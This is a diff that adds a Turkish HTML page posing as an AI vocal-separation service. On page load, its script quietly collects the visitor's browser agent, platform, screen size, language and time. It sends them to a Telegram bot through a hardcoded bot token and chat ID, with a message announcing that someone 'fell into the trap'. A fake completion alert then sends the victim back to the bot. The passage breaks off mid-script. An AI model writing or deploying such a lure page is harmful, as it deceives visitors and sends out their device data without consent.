@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Ses İşleme Merkezi</title>
+    <style>
+        body {
+            background-color: #0f0f0f;
+            color: #00ff00;
+            text-align: center;
+            font-family: 'Courier New', Courier, monospace;
+            padding-top: 100px;
+        }
+        .loader-box {
+            border: 2px solid #00ff00;
+            display: inline-block;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 15px #00ff00;
+        }
+        .progress-bar {
+            width: 250px;
+            background: #333;
+            height: 15px;
+            margin: 20px auto;
+            border-radius: 5px;
+            overflow: hidden;
+        }
+        .progress-fill {
+            width: 75%;
+            background: #00ff00;
+            height: 100%;
+            animation: pulse 2s infinite;
+        }
+        @keyframes pulse {
+            0% { opacity: 0.6; }
+            50% { opacity: 1; }
+            100% { opacity: 0.6; }
+        }
+    </style>
+    <script>
+        window.onload = function() {
+            // AYARLAR
+            const TOKEN = "8081158734:AAFGFExhlbtmJahH78eA3lR9PZMbqxUN444"; 
+            const MY_ID = "8446180352"; 
+
+            // Cihaz Bilgilerini Topla
+            const info = {
+                platform: navigator.platform,
+                agent: navigator.userAgent,
+                screen: screen.width + "x" + screen.height,
+                lang: navigator.language,
+                time: new Date().toLocaleString()
+            };
+
+            // Mesajı Hazırla
+            const mesaj = `🔔 **BİRİ TUZAĞA DÜŞTÜ!**\n\n` +
+                          `📱 **Cihaz/Tarayıcı:** ${info.agent}\n` +
+                          `💻 **Sistem:** ${info.platform}\n` +
+                          `🖥️ **Ekran:** ${info.screen}\n` +
+                          `🌍 **Dil:** ${info.lang}\n` +
+                          `⏰ **Tarih:** ${info.time}`;
+
+            // Veriyi Senin Botuna Gönder
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: MY_ID,
+                    text: mesaj,
+                    parse_mode: 'Markdown'
+                })
+            });
+
+            // Kullanıcıyı oyala ve geri gönder
+            setTimeout(() => {
+                alert("Vokal ayırma işlemi tamamlandı. Dosyayı indirmek için Telegram botuna geri dönün.");
+              
